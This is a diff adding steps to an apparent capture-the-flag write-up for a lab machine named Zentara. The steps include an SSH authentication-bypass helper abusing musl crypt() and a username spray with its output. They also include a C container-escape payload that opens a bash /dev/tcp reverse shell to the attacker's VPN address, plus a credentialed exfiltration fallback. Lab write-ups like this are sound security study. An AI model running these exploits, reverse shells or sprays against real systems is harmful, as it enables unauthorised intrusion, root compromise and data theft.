@@ -46,6 +46,20 @@ Nmap done: 1 IP address (1 host up) scanned in 9.07 seconds
 
 Those two lines set the board: one unauthenticated service with a musl-shaped banner and one web service already closed behind Basic auth. Port 80 answers an unauthenticated request with `401 Unauthorized` and `Basic realm="Zentara"`, so no application content is visible without a password. Port 22 is the more informative line: `OpenSSH 10.6` carries no distro suffix and no PAM marker in the version string. That missing suffix is the tell: Alpine containers ship with musl libc instead of glibc, and their OpenSSH build does not inherit the Ubuntu or Debian version string that nginx advertises next door. That mismatch opens a specific class of authentication-bypass hypotheses before any exploitation begins.
 
+A bare HEAD request confirms port 80 is closed behind Basic auth and names the realm.
+
+```bash
+curl -sI http://10.129.83.223/
+```
+
+```text
+HTTP/1.1 401 Unauthorized
+Server: nginx/1.24.0 (Ubuntu)
+Date: Sat, 27 Dec 2026 02:08:11 GMT
+Content-Type: text/html
+WWW-Authenticate: Basic realm="Zentara"
+```
+
 ![Browser prompting for HTTP Basic credentials on the Zentara site at 10.129.83.223](images/02-basic-auth.png)
 
 *Figure 2: The web service answers with an HTTP Basic challenge; the realm reads Zentara.*
@@ -56,7 +70,7 @@ With only 22 and 80 open, the arithmetic is simple: SSH is the only path that do
 
 The mechanism starts with a return value. In musl, `crypt()` returns `"*"` when the password is longer than 256 bytes. OpenSSH on Alpine, built without PAM, compares the shadow entry against `crypt(password, salt)`. A locked account stores `"*"` in `/etc/shadow`. Send a password over the 256-byte limit and `crypt()` returns `"*"`, which equals the lock marker. The password never has to be correct. The `alpine` account is locked, which is exactly what makes the comparison work.
 
-Delivery is the other half, and it starts with a wrong password. The first password attempt is deliberately wrong. That failed exchange primes the connection and gets the stored hash's salt into play, and OpenSSH keeps the TCP session open for another try. On the second askpass call in that same session, the helper sends 300 `A` characters. musl returns `"*"`, OpenSSH compares it with the locked `"*"` and accepts. The first attempt fails and the second succeeds on the same TCP connection; the state file in the helper is what changes its answer between calls.
+Delivery is the other half, and it starts with a wrong password. The first password attempt is deliberately wrong. That failed exchange primes the connection and gets the stored hash's salt into play, and OpenSSH keeps the TCP session open for another try. On the second askpass call in that same session, the helper sends 300 `A` characters. musl returns `"*"`, OpenSSH compares it with the locked `"*"` and accepts. The first attempt fails and the second succeeds on the same TCP connection; the state file in the helper is what changes its answer between calls. If a server ever closed the session after a single password attempt, the helper would never reach its second state and the attempt would stop at the first failure; the retry on the same connection is what makes the trick land.
 
 ```bash
 cat > /tmp/sshole.sh <<'EOF'
@@ -80,6 +94,35 @@ ssh -F /dev/null -p "$port" \
   "$user@$host" "$cmd"
 EOF
 chmod +x /tmp/sshole.sh
+```
+
+The account name is still the missing piece, and nothing in recon hands it over. The bypass is its own oracle: against a locked account on musl it returns a shell, against an ordinary account it returns `Permission denied`. Account discovery is therefore a short spray.
+
+```bash
+for u in admin bob alpine user zentara root; do
+  echo "== $u"
+  /tmp/sshole.sh 10.129.83.223 22 "$u" 'id' 2>&1 | head -1
+done
+```
+
+```text
+== admin
+admin@10.129.83.223: Permission denied (password).
+== bob
+bob@10.129.83.223: Permission denied (password).
+== alpine
+uid=1000(alpine) gid=1000(alpine) groups=1000(alpine)
+== user
+user@10.129.83.223: Permission denied (password).
+== zentara
+zentara@10.129.83.223: Permission denied (password).
+== root
+root@10.129.83.223: Permission denied (password).
+```
+
+Only `alpine` answers. The `bob` failure is an early hint that `bob` holds a real password hash rather than the `*` lock marker, which is exactly what makes it the odd one out later. Running the helper again on the account that answered, with the full default command, collects the container fingerprint:
+
+```bash
 /tmp/sshole.sh 10.129.83.223 22 alpine
 ```
 
@@ -108,6 +151,11 @@ The alpine home directory contains a `.mozilla` tree. Listing `~/.mozilla/firefo
 
 ```bash
 /tmp/sshole.sh 10.129.83.223 22 alpine 'ls ~/.mozilla/firefox'
+```
+
+```text
+profiles.ini
+zentara.default
 ```
 
 ```bash
@@ -242,8 +290,20 @@ Why xz, then? The deploy form and `/files` both accept `.tar.xz`, the deploy not
 
 The payload has to do two things at once: break out of the extraction namespace and keep a shell alive. A process started as a decompression helper is already root in the host's credential sense, but it is still inside the container's mount namespace. Mounting proc gives it a usable `/proc`, and `/proc/1/root` points at the host's root directory. `chroot` moves into that root, and bash does the rest.
 
+Set the callback to your own VPN address first, so the source compiles against the right IP.
+
 ```bash
-cat > /tmp/xz_trojan.c <<'EOF'
+LHOST=$(ip -4 addr show tun0 | awk '/inet /{print $2}' | cut -d/ -f1); echo "$LHOST"
+```
+
+```text
+10.10.17.155
+```
+
+The heredoc is unquoted, so `$LHOST` is substituted as the source is written.
+
+```bash
+cat > /tmp/xz_trojan.c <<EOF
 #include <stdio.h>
 #include <stdlib.h>
 #include <unistd.h>
@@ -254,13 +314,13 @@ int main(int argc, char *argv[]) {
     chroot("/proc/1/root");
     chdir("/");
     execl("/bin/bash", "bash", "-c",
-      "bash -i >& /dev/tcp/10.10.17.155/4444 0>&1", NULL);
+      "bash -i >& /dev/tcp/$LHOST/4444 0>&1", NULL);
     return 1;
 }
 EOF
 ```
 
-The mount and chroot are the escape. The reverse shell command targets `10.10.17.155:4444`, the attacker address, so once the helper runs, the host-side bash connects back.
+The mount and chroot are the escape. The reverse shell command targets `$LHOST:4444`, your own address (here `10.10.17.155`), so once the helper runs, the host-side bash connects back. Pick a listener port that is allowed outbound from the target.
 
 The container userland is musl, so I compiled statically; a dynamic glibc binary would not find its loader here. The archive keeps the path relative.
 
@@ -376,7 +436,7 @@ If outbound TCP were blocked, the same helper could exfiltrate without a shell. 
 sshpass -p 'CorrectHorseBatteryStaple' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null bob@10.129.83.223 'cat /workspace/host_exfil.txt'
 ```
 
-That fallback trades speed for reachability: no callback required, just a file in a path bob can open.
+The variant is built and uploaded the same way, with the reverse shell swapped for a write to `/workspace/host_exfil.txt`. That fallback trades speed for reachability: no callback required, just a file in a path bob can open. If the callback never lands, re-check `$LHOST`, the listener port, and outbound egress before assuming the escape failed.
 
 ## 7. What I learned
 
